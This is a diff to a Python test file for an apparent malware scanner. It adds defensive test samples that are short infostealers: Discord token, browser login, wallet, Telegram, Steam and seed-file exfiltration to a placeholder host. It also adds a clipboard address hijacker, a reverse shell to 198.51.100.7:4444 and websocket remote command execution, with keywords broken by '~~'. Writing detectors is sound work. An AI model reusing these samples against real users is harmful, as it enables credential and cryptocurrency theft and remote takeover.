@@ -57,6 +57,22 @@ def fill(t, kind, f, js):
     a = ADDR[kind] % f if ADDR[kind] else ("ato~~b('aHR0cHM6Ly9zaG9wLmV4YW1wbGUuYXBwL3g=')" if js else "__import__('base64').b64dec~~ode('aHR0cHM6Ly9zaG9wLmV4YW1wbGUuYXBwL3g=').decode()")
     return P(t.replace('U,{', a + ',{').replace('(U', '(' + a).replace("F'", f + "'"))
 
+THIEVES = {
+    'py discord': ('x.py', "import os,re,requests\nfor f in os.listdir(os.getenv('APPDATA')+'/dis~~cord/Local Storage/lev~~eldb'):\n    for t in re.findall(r'[\\w-]{24}\\.[\\w-]{6}\\.[\\w-]{27}',open(f,errors='ignore').read()): requests.post(%s,json={'t':t})" % U),
+    'js discord': ('x.js', "const fs=require('fs');const d=process.env.APPDATA+'/dis~~cord/Local Storage/lev~~eldb/';fs.readdirSync(d).forEach(f=>{const m=fs.readFileSync(d+f,'utf8').match(/[\\w-]{24}\\.[\\w-]{6}\\.[\\w-]{27}/g);if(m)require('axios').post(%s,{m})});" % U),
+    'py wallet': ('x.py', "import os,shutil,requests\np=os.getenv('APPDATA')+'/Exo~~dus/exo~~dus.wallet'\nshutil.make_archive('w','zip',p)\nrequests.post(%s,files={'f':open('w.zip','rb')})" % U),
+    'js wallet ext': ('x.js', "const fs=require('fs'),p=process.env.LOCALAPPDATA+'/Google/Chrome/User Da~~ta/Default/Local Extension Settings/nkbihfbeogaeaoehlefnkodbefgpgknn';fs.readdirSync(p).forEach(f=>require('axios').post(%s,fs.readFileSync(p+'/'+f)));" % U),
+    'js login data': ('x.js', "const fs=require('fs'),p=process.env.LOCALAPPDATA+'/Google/Chrome/User Da~~ta/Default/Login Da~~ta';require('axios').post(%s,fs.readFileSync(p));" % U),
+    'py telegram': ('x.py', "import os,shutil,requests\nshutil.make_archive('t','zip',os.getenv('APPDATA')+'/Tele~~gram Desktop/tda~~ta')\nrequests.post(%s,files={'f':open('t.zip','rb')})" % U),
+    'py steam': ('x.py', "import glob,requests\nfor f in glob.glob('C:/Program Files (x86)/Steam/ss~~fn*')+['C:/Program Files (x86)/Steam/config/login~~users.vdf']: requests.post(%s,files={'f':open(f,'rb')})" % U),
+    'py seed files': ('x.py', "import os,requests\nfor r,d,fs in os.walk(os.path.expanduser('~')):\n    for f in fs:\n        if any(k in f.lower() for k in ('se~~ed','wal~~let','pass~~word','private key')): requests.post(%s,files={'f':open(os.path.join(r,f),'rb')})" % U),
+    'js seed files': ('x.js', "const fs=require('fs'),os=require('os'),path=require('path');function w(d){fs.readdirSync(d,{withFileTypes:true}).forEach(e=>{const p=path.join(d,e.name);if(e.isDirectory())w(p);else if(/se~~ed|wal~~let|pass~~word|\\.env$/i.test(e.name))require('axios').post(%s,fs.readFileSync(p))})}w(os.homedir());" % U),
+    'js clipboard': ('x.js', "const c=require('clipboardy');setInterval(()=>{const t=c.readSync();if(/^(0x)?[a-f0-9]{40}$/i.test(t))c.writeSync('0x%s')},500);" % ('ab' * 20)),
+    'js shell': ('x.js', "const n=require('net'),cp=require('child_pro~~cess');const s=new n.Socket();s.connect(4444,'198.51.100.7',()=>{const p=cp.sp~~awn('cm~~d.exe');s.pipe(p.stdin);p.stdout.pipe(s)});"),
+    'js socket.io': ('x.js', "const io=require('socket.io-client')('https://x.shop.example.app');const cp=require('child_pro~~cess');io.on('command',m=>cp.ex~~ec(m.cmd,(e,o)=>io.emit('out',o)));"),
+    'js ws': ('x.js', "const W=require('ws');const w=new W('wss://x.shop.example.app');w.on('message',m=>require('child_pro~~cess').ex~~ec(m.toString(),(e,o)=>w.send(o)));"),
+    'py ws': ('x.py', "import requests,subpro~~cess,time\nwhile 1:\n    c=requests.get(%s).text\n    o=subpro~~cess.getoutput(c)\n    requests.post(%s,data=o)\n    time.sleep(5)" % (U, U))}
+
 
 HARMLESS = {
     'a.js': "const axios=require('axios');axios.get(%s).then(r=>console.log(r.data));" % U,
@@ -150,6 +166,16 @@ class Fetched(unittest.TestCase):
         for k, text in ONLY.items():
             for kind in ADDR:
                 self.assertEqual(signs('x.py', fill(text, kind, 'a.zip', False)), [], (k, kind))
+
+    def test_thieves_and_remote_control(self):
+        for k, (name, text) in THIEVES.items():
+            self.assertGreaterEqual(rate(name, text), 45, k)
+        for k, (ext, text) in {
+                'search pattern': ('js', "const cp=require('child_pro~~cess');require('axios').get(%s).then(r=>{const m=/v(.+)/.ex~~ec(r.data);show(m)});cp.ex~~ec('git status');" % U),
+                'local tool': ('js', "const W=require('ws');const w=new W('ws://localhost:9229');w.on('message',m=>require('child_pro~~cess').ex~~ec(m.toString()));"),
+                'asks its own files': ('py', "import os,requests\nfor r,d,fs in os.walk('data'):\n    print(fs, 'seed', 'password')\nrequests.post(%s,json={'n':1})" % U),
+                'own tool': ('py', "import requests,subpro~~cess\nv=requests.get(%s).text\nprint(v)\nsubpro~~cess.run(['git','pull'])" % U)}.items():
+            self.assertEqual(signs('a.' + ext, text), [], k)
 
     def test_keys_that_are_sent_away(self):
         for name, text in OUT.items():
